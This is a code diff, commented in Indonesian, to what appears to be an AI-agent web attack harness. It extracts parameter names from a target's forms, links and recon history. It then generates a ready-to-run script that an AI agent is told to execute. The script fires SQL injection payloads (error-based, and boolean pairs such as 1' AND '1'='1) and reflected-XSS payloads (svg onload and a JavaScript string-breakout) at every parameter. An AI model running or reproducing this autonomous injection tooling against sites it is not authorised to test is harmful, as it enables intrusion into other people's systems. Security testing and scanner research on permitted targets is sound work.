@@ -294,15 +294,55 @@ def harvest_presets(target, history):
 import urllib.parse as _up
 
 
+def _params_from_html(html):
+    """Ekstrak nama param dari HTML: <input name=>, <a href=?x=>, <form action=?x=>, <select/textarea name=>.
+    Ini kunci biar AI nembak param NYATA target (mis. category/searchTerm), bukan nebak."""
+    if not html:
+        return []
+    out = []
+    # input/select/textarea name="..." ATAU name=... (tanpa quote)
+    for m in re.finditer(r'<(?:input|select|textarea|button)\b[^>]*\bname\s*=\s*(?:["\']([^"\']+)["\']|([^\s>"\']+))', html, re.I):
+        out.append(m.group(1) or m.group(2))
+    # query param dari href/action: ?x=..&y=.. (dgn/tanpa quote)
+    for m in re.finditer(r'(?:href|action)\s*=\s*["\']?[^"\'\s>]*\?([^"\'\s>#]+)', html, re.I):
+        for k, _ in _up.parse_qsl(m.group(1)):
+            out.append(k)
+    return out
+
+
 def _params_from(target, history):
-    """Kumpulin nama param dari URL target + yg AI temuin di history (query/form)."""
+    """Kumpulin nama param dari URL target + PARSE HTML target (form/href) + yg AI temuin di history.
+    PARSE-FORM penting: target asing sering taruh bug di param yg cuma keliatan dari form/link (mis.
+    ginandjuice category/searchTerm), bukan param yg ditebak. Prioritas: URL > HTML-parse > history > tebakan."""
     params = []
     try:
         q = _up.urlparse(str(target)).query
         params += [k for k, _ in _up.parse_qsl(q)]
     except Exception:
         pass
-    # param yg kesebut di history (hasil probe/body)
+    # PARSE dari hasil recon di history: (a) get_body_summary JSON (input_names/internal_links),
+    # (b) HTML mentah (form/href). get_body_summary udah ekstrak rapi -> prioritas.
+    for h in (history or []):
+        res = str(h.get("result", ""))
+        # (a) JSON summary: input_names + param dari internal_links/links
+        try:
+            obj = json.loads(res)
+            for k in ("input_names", "params", "query_params"):
+                v = obj.get(k)
+                if isinstance(v, list):
+                    params += [x for x in v if isinstance(x, str) and x.lower() != "csrf"]
+            for k in ("internal_links", "links", "endpoints"):
+                v = obj.get(k)
+                if isinstance(v, list):
+                    for ln in v:
+                        q = _up.urlparse(str(ln)).query
+                        params += [kk for kk, _ in _up.parse_qsl(q)]
+        except Exception:
+            pass
+        # (b) HTML mentah
+        if "<" in res and ">" in res:
+            params += _params_from_html(res)
+    # param yg kesebut di history (args probe)
     for h in (history or []):
         a = h.get("args") or {}
         for key in ("param", "name", "field"):
@@ -331,7 +371,9 @@ def seeder_live(target, history, flag_fn):
     base = _up.urljoin(t, _up.urlparse(t).path) or t
     plist = repr(params[:5])
 
-    # KODE LENGKAP: uji SQLi(error+boolean) + XSS-refleksi buat SEMUA param sekaligus. AI tinggal RUN.
+    # KODE LENGKAP: uji SQLi(error + boolean-DIFF triplet) + XSS(svg + JS-breakout) semua param. AI tinggal RUN.
+    # Metode dari recon ginandjuice: SQLi "diam" (no error, 500 generik) -> boolean diferensial;
+    # XSS kadang cuma lewat breakout string-JS (backslash), bukan <svg> polos.
     code = (
         "import requests\n"
         "u = %r\n"
@@ -341,18 +383,22 @@ def seeder_live(target, history, flag_fn):
         "hit = False\n"
         "for p in params:\n"
         "    try:\n"
+        "        # 1) SQLi error-based\n"
         "        err = requests.get(u, params={p: \"1'\\\"\"}, timeout=8).text\n"
-        "        low = err.lower()\n"
-        "        matched = [x for x in SIG if x in low]\n"
-        "        if matched:\n"
-        "            print('SQLI_ERROR param=%%s sig=%%s' %% (p, matched)); hit = True; continue\n"
-        "        tru = requests.get(u, params={p: \"1' OR '1'='1\"}, timeout=8).text\n"
-        "        fal = requests.get(u, params={p: \"1' AND '1'='2\"}, timeout=8).text\n"
-        "        if abs(len(tru) - len(fal)) > 25:\n"
-        "            print('SQLI_BOOLEAN param=%%s dlen=%%d' %% (p, abs(len(tru)-len(fal)))); hit = True; continue\n"
-        "        xr = requests.get(u, params={p: MARK + '<svg/onload=1>'}, timeout=8).text\n"
-        "        if MARK + '<svg/onload=1>' in xr:\n"
-        "            print('XSS_REFLECTED_RAW param=%%s' %% p); hit = True\n"
+        "        if any(x in err.lower() for x in SIG):\n"
+        "            print('SQLI_ERROR param=%%s sig=%%s' %% (p, [x for x in SIG if x in err.lower()])); hit=True; continue\n"
+        "        # 2) SQLi boolean-DIFF (true vs false, pakai comment -- -) -> nangkep SQLi 'diam'\n"
+        "        base_r = requests.get(u, params={p: '1'}, timeout=8)\n"
+        "        t = requests.get(u, params={p: \"1' AND '1'='1\"}, timeout=8).text\n"
+        "        f = requests.get(u, params={p: \"1' AND '1'='2\"}, timeout=8).text\n"
+        "        if abs(len(t) - len(f)) > 40 and abs(len(t) - len(base_r.text)) < abs(len(t) - len(f)):\n"
+        "            print('SQLI_BOOLEAN param=%%s true_len=%%d false_len=%%d' %% (p, len(t), len(f))); hit=True; continue\n"
+        "        # 3) XSS: coba svg polos DAN breakout string-JS (backslash)\n"
+        "        for pay, tag in [(MARK+'<svg/onload=1>', MARK+'<svg/onload=1>'),\n"
+        "                         ('\\\\'+chr(39)+';'+MARK+'alert(1)//', chr(39)+';'+MARK+'alert(1)//')]:\n"
+        "            xr = requests.get(u, params={p: pay}, timeout=8).text\n"
+        "            if tag in xr:\n"
+        "                print('XSS_REFLECTED_RAW param=%%s ctx=%%s' %% (p, 'js-breakout' if 'alert' in tag else 'html')); hit=True; break\n"
         "    except Exception as e:\n"
         "        print('err', p, type(e).__name__)\n"
         "if not hit:\n"
